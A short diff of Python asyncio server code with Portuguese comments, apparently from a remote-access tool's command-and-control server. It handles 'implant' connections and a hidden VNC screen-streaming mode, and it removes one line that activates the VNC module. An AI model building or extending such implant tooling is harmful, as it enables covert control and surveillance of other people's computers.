@@ -85,7 +85,6 @@ async def handle_implant(reader: asyncio.StreamReader,
             # o modo VNC do handle_implant principal não precisa mais
             # mandar STREAM (o dedicado já streama)
             vncmod.vnc_bind_writer(hid, writer, hidden)
-            vncmod.vnc_activate(hid)
             try:
                 while True:
                     frame = await asyncio.wait_for(
